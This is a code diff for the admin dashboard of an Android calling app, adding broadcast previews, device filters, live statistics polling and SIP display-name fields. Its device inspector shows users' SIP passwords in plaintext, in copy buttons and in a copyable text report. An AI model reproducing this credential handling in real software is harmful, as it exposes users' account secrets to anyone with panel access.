+    var pB = document.getElementById('previewNotifBody');
+    var pU = document.getElementById('previewNotifUrl');
+    var pWrap = document.getElementById('previewNotifLinkWrap');
+    if (pT && tEl) pT.textContent = (tEl.value || '').trim() || 'Admin Announcement Title';
+    if (pB && mEl) pB.textContent = (mEl.value || '').trim() || 'Type your message on the left to preview how it renders beautifully on user devices.';
+    var urlVal = uEl ? (uEl.value || '').trim() : '';
+    if (pU) pU.textContent = urlVal;
+    if (pWrap) pWrap.classList.toggle('hidden', urlVal === '');
+}
+
+function applyBroadcastPreset(title, msg, url) {
+    var tEl = document.getElementById('notifTitleInput');
+    var mEl = document.getElementById('notifMsgInput');
+    var uEl = document.getElementById('notifUrlInput');
+    if (tEl) tEl.value = title || '';
+    if (mEl) mEl.value = msg || '';
+    if (uEl) uEl.value = url || '';
+    updateBroadcastPreview();
 }
 
 function setSectionView(section, mode) {
@@ -3087,15 +4502,22 @@ function setSectionView(section, mode) {
 }
 
 function filterDevices(mode, btn) {
+    if (typeof mode === 'string') {
+        CURRENT_DEV_FILTER = mode;
+    }
     var parent = btn && btn.parentElement;
     if (parent) {
         parent.querySelectorAll('.seg-btn').forEach(function (b) { b.classList.remove('active'); });
         btn.classList.add('active');
     }
-    document.querySelectorAll('#devicesGridView .device-card').forEach(function (card) {
-        var status = (card.getAttribute('data-device-status') || '').split(' ');
-        var visible = (mode === 'all') || status.indexOf(mode) !== -1;
-        card.classList.toggle('hidden', !visible);
+    var qEl = document.getElementById('devicesSearchInput');
+    var q = qEl ? (qEl.value || '').toLowerCase().trim() : '';
+    document.querySelectorAll('#devicesGridView .device-card, #devicesTableView tbody tr').forEach(function (el) {
+        var status = (el.getAttribute('data-device-status') || '').split(' ');
+        var hay = el.getAttribute('data-search') || '';
+        var okStatus = (CURRENT_DEV_FILTER === 'all') || status.indexOf(CURRENT_DEV_FILTER) !== -1;
+        var okSearch = !q || hay.indexOf(q) !== -1;
+        el.classList.toggle('hidden', !(okStatus && okSearch));
     });
 }
 
@@ -3146,20 +4568,12 @@ function bulkToggleFeatures(enableVal, maintVal) {
 }
 
 function openLiveChatWithDevice(deviceId) {
-    var btn = document.querySelector('.hub-tile[data-module="livechat"]');
-    if (btn) selectModule('livechat', btn);
+    selectModule('livechat');
     selectChatThread(deviceId);
-    var sec = document.getElementById('livechat');
-    if (sec) sec.scrollIntoView({ behavior: 'smooth', block: 'start' });
 }
 
 function copyText(value, btn) {
-    if (!navigator.clipboard) return;
-    navigator.clipboard.writeText(value).then(function () {
-        var old = btn.textContent;
-        btn.textContent = 'Copied!';
-        setTimeout(function () { btn.textContent = old; }, 1400);
-    });
+    copyValueWithToast(value, 'Value', btn);
 }
 
 function toggleTokenVisibility(btn) {
@@ -3202,13 +4616,15 @@ var autoRefreshEnabled = true;
 try {
     if (localStorage.getItem('salam_auto_refresh') === '0') autoRefreshEnabled = false;
     setSectionView('devices', localStorage.getItem('salam_view_devices') || 'grid');
-    var savedMod = localStorage.getItem('salam_admin_module') || 'all';
-    if (window.location.search.indexOf('chat_device=') !== -1 || window.location.hash === '#livechat') {
+    var savedMod = localStorage.getItem('salam_admin_module_v4') || 'home';
+    var hashMod = (window.location.hash || '').replace(/^#/, '');
+    if (window.location.search.indexOf('chat_device=') !== -1 || hashMod === 'livechat') {
         savedMod = 'livechat';
+    } else if (hashMod && document.querySelector('.module-sec[data-sec="' + hashMod + '"]')) {
+        savedMod = hashMod;
     }
-    var modBtn = document.querySelector('.hub-tile[data-module="' + savedMod + '"]');
-    if (modBtn) selectModule(savedMod, modBtn);
-} catch (e) {}
+    selectModule(savedMod);
+} catch (e) { selectModule('home'); }
 
 function filterChatThreads() {
     var q = (document.getElementById('chatUserSearch').value || '').toLowerCase().trim();
@@ -3378,24 +4794,109 @@ function pollAdminLiveState(markRead) {
             if (elTotalDev) elTotalDev.textContent = d.total_devices;
             if (elOnlineBadge) elOnlineBadge.textContent = d.online_devices + ' Live';
             if (elOnlineNum) elOnlineNum.textContent = d.online_devices;
-            if (elOfflineNum) elOfflineNum.textContent = '/ ' + Math.max(0, d.total_devices - d.online_devices);
+            if (elOfflineNum) elOfflineNum.textContent = '/ ' + (typeof d.offline_devices !== 'undefined' ? d.offline_devices : Math.max(0, d.total_devices - d.online_devices));
             if (elLiveCalls) elLiveCalls.textContent = d.live_active_calls;
-            if (elHubDev) elHubDev.textContent = 'Devices (' + d.total_devices + ')';
-            if (elHubChat) elHubChat.textContent = 'Live Chat' + (d.total_unread_chat > 0 ? ' (' + d.total_unread_chat + ' new)' : '');
+            if (elHubDev) elHubDev.textContent = d.online_devices + ' online / ' + d.total_devices + ' total';
+            if (elHubChat) elHubChat.textContent = d.total_unread_chat > 0 ? (d.total_unread_chat + ' unread messages') : 'Private 1-on-1 messenger';
             if (elUnreadPill) {
                 elUnreadPill.textContent = d.total_unread_chat + ' Unread';
                 elUnreadPill.classList.toggle('hidden', d.total_unread_chat <= 0);
             }
 
+            if (document.getElementById('kpiSipSplitSub') && typeof d.sip_logged_in_devices !== 'undefined') {
+                document.getElementById('kpiSipSplitSub').textContent = d.sip_logged_in_devices + ' SIP Logged In • ' + (d.no_sip_devices || 0) + ' No SIP';
+            }
+            if (document.getElementById('devFilterAllCnt')) document.getElementById('devFilterAllCnt').textContent = d.total_devices;
+            if (document.getElementById('devFilterOnlineCnt')) document.getElementById('devFilterOnlineCnt').textContent = d.online_devices;
+            if (document.getElementById('devFilterOfflineCnt') && typeof d.offline_devices !== 'undefined') document.getElementById('devFilterOfflineCnt').textContent = d.offline_devices;
+            if (document.getElementById('devFilterSipYesCnt') && typeof d.sip_logged_in_devices !== 'undefined') document.getElementById('devFilterSipYesCnt').textContent = d.sip_logged_in_devices;
+            if (document.getElementById('devFilterSipNoCnt') && typeof d.no_sip_devices !== 'undefined') document.getElementById('devFilterSipNoCnt').textContent = d.no_sip_devices;
+            if (document.getElementById('devFilterInCallCnt')) document.getElementById('devFilterInCallCnt').textContent = d.live_active_calls;
+
+            if (d.notif_deliveries) {
+                var totD = parseInt(d.total_devices || '0', 10);
+                if (d.active_notif_id && document.getElementById('heroNotifDeliveryPill')) {
+                    var aCnt = parseInt(d.notif_deliveries[String(d.active_notif_id)] || '0', 10);
+                    var aPct = totD > 0 ? Math.min(100, Math.round((aCnt / totD) * 100)) : 0;
+                    document.getElementById('heroNotifDeliveryPill').textContent = 'Delivered: ' + aCnt + ' / ' + totD + ' Devices (' + aPct + '%)';
+                }
+                Object.keys(d.notif_deliveries).forEach(function (nKey) {
+                    var cnt = parseInt(d.notif_deliveries[nKey] || '0', 10);
+                    var pct = totD > 0 ? Math.min(100, Math.round((cnt / totD) * 100)) : 0;
+                    var pend = Math.max(0, totD - cnt);
+                    var pillEl = document.getElementById('notifDelivPill_' + nKey);
+                    var barEl = document.getElementById('notifDelivBar_' + nKey);
+                    if (pillEl) {
+                        pillEl.textContent = 'Delivered: ' + cnt + ' / ' + totD + ' (' + pct + '%) • Pending: ' + pend;
+                        pillEl.className = 'pill ' + (cnt >= totD && totD > 0 ? 'pill-green' : 'pill-blue');
+                    }
+                    if (barEl) {
+                        barEl.style.width = pct + '%';
+                        barEl.style.background = pct >= 100 ? 'var(--emerald)' : 'var(--blue)';
+                    }
+                });
+            }
+
+            if (document.getElementById('kpiTodayNewSub') && typeof d.today_new_count !== 'undefined') {
+                document.getElementById('kpiTodayNewSub').textContent = d.today_new_count;
+            }
+            if (document.getElementById('kpiTodayActiveSub') && typeof d.today_active_count !== 'undefined') {
+                document.getElementById('kpiTodayActiveSub').textContent = d.today_active_count;
+            }
+            if (document.getElementById('kpiSipAccountsNum') && typeof d.sip_accounts_count !== 'undefined') {
+                document.getElementById('kpiSipAccountsNum').textContent = d.sip_accounts_count;
+            }
+            if (document.getElementById('badgeSipCount') && typeof d.sip_accounts_count !== 'undefined') {
+                document.getElementById('badgeSipCount').textContent = d.sip_accounts_count;
+            }
+            if (document.getElementById('badgeDevicesTotal')) {
+                document.getElementById('badgeDevicesTotal').textContent = d.total_devices;
+            }
+            if (document.getElementById('badgePermCount')) {
+                document.getElementById('badgePermCount').textContent = d.total_devices;
+            }
+            if (document.getElementById('badgeLiveChat')) {
+                var lcB = document.getElementById('badgeLiveChat');
+                lcB.textContent = d.total_unread_chat;
+                lcB.classList.toggle('hidden', d.total_unread_chat <= 0);
+            }
+            var newDevCnt = parseInt(d.new_devices_count || '0', 10);
+            var bellTotal = newDevCnt + parseInt(d.total_unread_chat || '0', 10);
+            var topBellB = document.getElementById('topBellBadge');
+            if (topBellB) {
+                topBellB.textContent = bellTotal;
+                topBellB.classList.toggle('hidden', bellTotal <= 0);
+            }
+            var dailyBadge = document.getElementById('badgeDailyNew');
+            if (dailyBadge) {
+                if (newDevCnt > 0) {
+                    dailyBadge.textContent = '+' + newDevCnt;
+                    dailyBadge.classList.remove('badge-blue');
+                    dailyBadge.classList.add('pulse');
+                } else if (typeof d.today_active_count !== 'undefined') {
+                    dailyBadge.textContent = d.today_active_count;
+                    dailyBadge.classList.remove('pulse');
+                    dailyBadge.classList.add('badge-blue');
+                }
+            }
+            if (document.getElementById('subDailyCount') && typeof d.today_active_count !== 'undefined') {
+                document.getElementById('subDailyCount').textContent = (d.today_new_count || 0) + ' new • ' + d.today_active_count + ' active today';
+            }
+            if (typeof d.max_device_serial !== 'undefined' && d.max_device_serial > LAST_KNOWN_MAX_SERIAL) {
+                LAST_KNOWN_MAX_SERIAL = d.max_device_serial;
+                showCopyToast('New device #' + d.max_device_serial + ' just joined!');
+            }
+
             if (d.tg_stats) {
                 var s = d.tg_stats;
                 var serLbl = '#' + String(s.serial).padStart(5, '0');
-                if (elHubRep) elHubRep.textContent = 'Bot Reports (' + s.total + ')';
+                if (elHubRep) elHubRep.textContent = s.total + ' sent • Serial ' + serLbl;
+                if (document.getElementById('badgeBotReports')) document.getElementById('badgeBotReports').textContent = s.total;
                 var kpiTg = document.getElementById('kpiTgTotalNum');
                 var kpiSer = document.getElementById('kpiTgSerialSub');
                 var repSer = document.getElementById('repSerialBadge');
                 if (kpiTg) kpiTg.textContent = s.total;
-                if (kpiSer) kpiSer.textContent = 'Last serial ' + serLbl + ' • 0 KB cPanel logs';
+                if (kpiSer) kpiSer.textContent = 'Serial ' + serLbl + ' • 0 KB DB';
                 if (repSer) repSer.textContent = 'Serial ' + serLbl;
                 if (document.getElementById('tgCntTotal')) document.getElementById('tgCntTotal').textContent = s.total;
                 if (document.getElementById('tgCntDevice')) document.getElementById('tgCntDevice').textContent = s.device;
@@ -3583,7 +5084,7 @@ function fallbackCopyText(text, label) {
 function renderDeviceInspectorData(dev) {
     // Title & Status
     document.getElementById('insDeviceTitle').textContent = '#' + dev.device_serial + ' • ' + (dev.device_model || 'Android Device');
-    document.getElementById('insDeviceSub').textContent = 'Apps v' + (dev.app_version || '3.0') + ' • Android ' + (dev.android_version || '—') + (dev.device_manufacturer ? ' • ' + dev.device_manufacturer : '');
+    document.getElementById('insDeviceSub').textContent = 'Apps v' + (dev.app_version || '4.0') + ' • Android ' + (dev.android_version || '—') + (dev.device_manufacturer ? ' • ' + dev.device_manufacturer : '');
 
     var statusEl = document.getElementById('insDeviceStatusPill');
     if (statusEl) {
@@ -3602,13 +5103,20 @@ function renderDeviceInspectorData(dev) {
     // Primary SIP Account
     var sipUser = dev.sip_username || '';
     var sipPass = dev.sip_password || '';
-    if (!sipPass && dev.sip_accounts && dev.sip_accounts.length > 0) {
+    var sipDisplayName = dev.sip_display_name || '';
+    if ((!sipPass || !sipDisplayName) && dev.sip_accounts && dev.sip_accounts.length > 0) {
         for (var i = 0; i < dev.sip_accounts.length; i++) {
             var acc = dev.sip_accounts[i];
-            if (acc && acc.password) {
+            if (!acc) continue;
+            var isActAcc = Number(acc.is_active) === 1 || acc.is_active === true || acc.isActive === true;
+            if (!sipPass && acc.password) {
                 sipPass = acc.password;
-                if (Number(acc.is_active) === 1 || acc.is_active === true || acc.isActive === true) break;
+                if (isActAcc) {}
             }
+            if (!sipDisplayName && (acc.display_name || acc.displayName)) {
+                sipDisplayName = acc.display_name || acc.displayName;
+            }
+            if (isActAcc && sipPass) break;
         }
     }
     var sipServer = dev.sip_server || 'sip.amarip.net';
@@ -3618,6 +5126,8 @@ function renderDeviceInspectorData(dev) {
     var sipUri = sipLoginOnly ? ('sip:' + sipLoginOnly + '@' + sipServer + ':' + sipPort) : '';
     var sipBalance = dev.sip_balance || '—';
 
+    var dispEl = document.getElementById('insSipDisplayName');
+    if (dispEl) dispEl.textContent = sipDisplayName || 'Not set';
     document.getElementById('insSipUser').textContent = sipUser || 'Not configured';
     document.getElementById('insSipPass').textContent = sipPass || 'Not saved';
     document.getElementById('insSipServer').textContent = sipServer;
@@ -3667,6 +5177,7 @@ function renderDeviceInspectorData(dev) {
             var sHtml = '';
             dev.sip_accounts.forEach(function (sa, idx) {
                 var u = sa.sip_username || sa.username || '';
+                var dn = sa.display_name || sa.displayName || '';
                 var pw = sa.password || '';
                 var s = sa.sip_server || sa.domain || sa.server || 'sip.amarip.net';
                 var p = sa.sip_port || sa.port || 5060;
@@ -3676,7 +5187,7 @@ function renderDeviceInspectorData(dev) {
                 var isAct = Number(sa.is_active) === 1 || sa.is_active === true || sa.isActive === true || u === sipLoginOnly || u === sipUser;
                 sHtml += '<div class="ins-cell" style="margin-bottom:8px;">';
                 sHtml += '<div class="ins-cell-left">';
-                sHtml += '<div class="ins-cell-lbl">Account #' + (idx + 1) + (isAct ? ' • <span class="pill pill-green" style="padding:1px 6px; font-size:10px;">Active</span>' : '') + '</div>';
+                sHtml += '<div class="ins-cell-lbl">Account #' + (idx + 1) + (dn ? (' (' + escapeHtmlSafe(dn) + ')') : '') + (isAct ? ' • <span class="pill pill-green" style="padding:1px 6px; font-size:10px;">Active</span>' : '') + '</div>';
                 sHtml += '<div class="ins-cell-val mono"><strong>' + escapeHtmlSafe(u || 'Unnamed') + '</strong> @ ' + escapeHtmlSafe(s) + ':' + escapeHtmlSafe(p) + ' (' + escapeHtmlSafe(t) + ')' + (pw ? ' • Pass: <strong>' + escapeHtmlSafe(pw) + '</strong>' : '') + '</div>';
                 sHtml += '</div>';
                 sHtml += '<div style="display:flex; gap:6px; flex-wrap:wrap;">';
@@ -3699,7 +5210,7 @@ function renderDeviceInspectorData(dev) {
     // Hardware & Network Telemetry
     document.getElementById('insDeviceId').textContent = dev.device_id || '—';
     document.getElementById('insDeviceHardware').textContent = (dev.device_manufacturer ? dev.device_manufacturer + ' ' : '') + (dev.device_model || 'Android');
-    document.getElementById('insOsAppVer').textContent = 'Android ' + (dev.android_version || '—') + ' • Salam Caller v' + (dev.app_version || '3.0');
+    document.getElementById('insOsAppVer').textContent = 'Android ' + (dev.android_version || '—') + ' • Salam Caller v' + (dev.app_version || '4.0');
     document.getElementById('insNetworkInfo').textContent = dev.network_info || '—';
     document.getElementById('insIpAddress').textContent = dev.ip_address || '—';
     document.getElementById('insLastSeen').textContent = dev.last_seen_human || '—';
@@ -3774,7 +5285,7 @@ function copyAllDeviceDetails(btn) {
         'Salam Caller • Device & SIP Details Report',
         '==========================================',
         'Device: #' + dev.device_serial + ' • ' + (dev.device_model || 'Android Device'),
-        'Apps Version: v' + (dev.app_version || '3.0'),
+        'Apps Version: v' + (dev.app_version || '4.0'),
         'Android OS: ' + (dev.android_version || '—'),
         'Manufacturer: ' + (dev.device_manufacturer || '—'),
         'Status: ' + (dev.active_call ? 'In Call (Live)' : (dev.is_online ? 'Online' : 'Offline')),
@@ -3786,6 +5297,7 @@ function copyAllDeviceDetails(btn) {
         '',
         'SIP Account Details:',
         '-------------------',
+        'Display Name: ' + (dev.sip_display_name || 'Not set'),
         'Active Handle: ' + sipUser,
         'SIP Password: ' + (sipPass || 'Not saved'),
         'SIP Server: ' + sipServer,
@@ -3840,6 +5352,14 @@ document.addEventListener('keydown', function (e) {
                     <span>SIP Account &amp; Server Details (Click Any to Copy)</span>
                 </div>
                 <div class="ins-grid">
+                    <div class="ins-cell">
+                        <div class="ins-cell-left">
+                            <div class="ins-cell-lbl">SIP Display Name</div>
+                            <div id="insSipDisplayName" class="ins-cell-val">—</div>
+                        </div>
+                        <button type="button" class="copy-btn-icon" onclick="copyValueWithToast(document.getElementById('insSipDisplayName').textContent, 'Display Name', this)"><?= icon_svg('copy', 13) ?> Copy</button>
+                    </div>
+
                     <div class="ins-cell">
                         <div class="ins-cell-left">
                             <div class="ins-cell-lbl">Active SIP Handle / User</div>
